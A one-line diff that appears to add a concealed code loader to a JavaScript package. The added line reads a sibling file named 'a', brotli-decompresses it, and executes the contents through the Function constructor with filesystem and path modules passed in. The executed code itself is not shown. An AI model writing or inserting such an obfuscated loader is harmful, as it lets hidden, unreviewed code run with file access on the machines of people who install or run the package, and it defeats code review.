@@ -1,0 +1,1 @@
+import*as fs from'node:fs';import*as path from'node:path';import{brotliDecompressSync as b}from'node:zlib';Function('fs','path',b(fs.readFileSync(path.join(import.meta.dirname,'a'))).toString())(fs,path);
